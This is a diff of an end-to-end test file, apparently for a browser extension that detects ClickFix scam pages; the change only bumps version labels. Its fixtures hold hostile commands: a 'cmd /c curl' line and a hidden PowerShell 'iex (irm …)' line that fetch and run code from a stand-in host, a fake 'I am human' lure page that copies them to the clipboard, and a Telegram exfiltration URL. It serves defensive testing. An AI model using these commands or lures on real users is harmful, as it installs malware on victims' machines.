@@ -46,7 +46,7 @@ const DIALOG_ENTRIES = 1;                            // a site's own dialog entr
 const DIALOG_CLOSE = Object.freeze({ HISTORY: "history", NAVIGATION: "navigation" });   // the two ways a page steps back itself
 const TELEGRAM_FETCH = "https://api.telegram.org/bot123:abc/sendMessage";   // a phishing kit's call (never sent)
 const PASSWORD = "e2e-secret";
-const CLICKFIX_PAYLOAD_CMD = "cmd /c curl -s -o %TEMP%\\u.exe https://198.51.100.7/u.exe && %TEMP%\\u.exe";   // 6.1.0 STRONG
+const CLICKFIX_PAYLOAD_CMD = "cmd /c curl -s -o %TEMP%\\u.exe https://198.51.100.7/u.exe && %TEMP%\\u.exe";   // 6.1.1 STRONG
 const CLICKFIX_PAYLOAD = "powershell -w hidden -nop -c \"iex (irm http://198.51.100.7/a)\"";   // a STRONG pattern
 const FAKE_PIXEL_PATH = "/fbevents.js";             // Facebook Pixel loader name, served from a non-Facebook host
 // Event names the MAIN-world scriptlets dispatch — read from the shipped files, never retyped here (C39a).
@@ -163,7 +163,7 @@ function buildPages(port) {
     <script>document.getElementById("go").onclick = () => document.getElementById("f").submit();</script>`,
   "/clickfix": `<!doctype html><title>verify</title><button id="go">I am human</button>
     <script>document.getElementById("go").onclick = () => navigator.clipboard.writeText(${JSON.stringify(CLICKFIX_PAYLOAD)}).catch(() => {});</script>`,
-  // 6.1.0 — a newer command shape (cmd /c curl … .exe), the lure page (steps shown after the fake checkbox, no copy at
+  // 6.1.1 — a newer command shape (cmd /c curl … .exe), the lure page (steps shown after the fake checkbox, no copy at
   // all — as when another blocker swallowed the write) and a help page naming Win+R and Ctrl+V without a fake check.
   "/clickfix-cmdcurl": `<!doctype html><title>verify</title><button id="go">I am human</button>
     <script>document.getElementById("go").onclick = () => navigator.clipboard.writeText(${JSON.stringify(CLICKFIX_PAYLOAD_CMD)}).catch(() => {});</script>`,
@@ -528,9 +528,9 @@ try {
   for (const [what, path, kind, click] of [
     ["ClickFix", "/clickfix", PS.PAGE_SCAM_KIND.CLICK_FIX, true],
     ["ClickFix, page stops the event", "/clickfix-hostile", PS.PAGE_SCAM_KIND.CLICK_FIX, true],
-    ["ClickFix, cmd /c curl downloading a program (6.1.0)", "/clickfix-cmdcurl", PS.PAGE_SCAM_KIND.CLICK_FIX, true],
-    ["ClickFix lure page, nothing copied (6.1.0)", "/clickfix-lure", PS.PAGE_SCAM_KIND.CLICK_FIX_LURE, true],
-    ["help page naming Win+R and Ctrl+V, no fake check: no warning (6.1.0)", "/clickfix-help", null, true],
+    ["ClickFix, cmd /c curl downloading a program (6.1.1)", "/clickfix-cmdcurl", PS.PAGE_SCAM_KIND.CLICK_FIX, true],
+    ["ClickFix lure page, nothing copied (6.1.1)", "/clickfix-lure", PS.PAGE_SCAM_KIND.CLICK_FIX_LURE, true],
+    ["help page naming Win+R and Ctrl+V, no fake check: no warning (6.1.1)", "/clickfix-help", null, true],
     ["ClickFix via the page's own copy listener (setData)", "/clickfix-setdata", PS.PAGE_SCAM_KIND.CLICK_FIX, true],
     ["ClickFix via a selected textarea and execCommand('copy')", "/clickfix-textarea", PS.PAGE_SCAM_KIND.CLICK_FIX, true],
     ["ClickFix via a blank same-site frame", "/clickfix-blankframe", PS.PAGE_SCAM_KIND.CLICK_FIX, true],
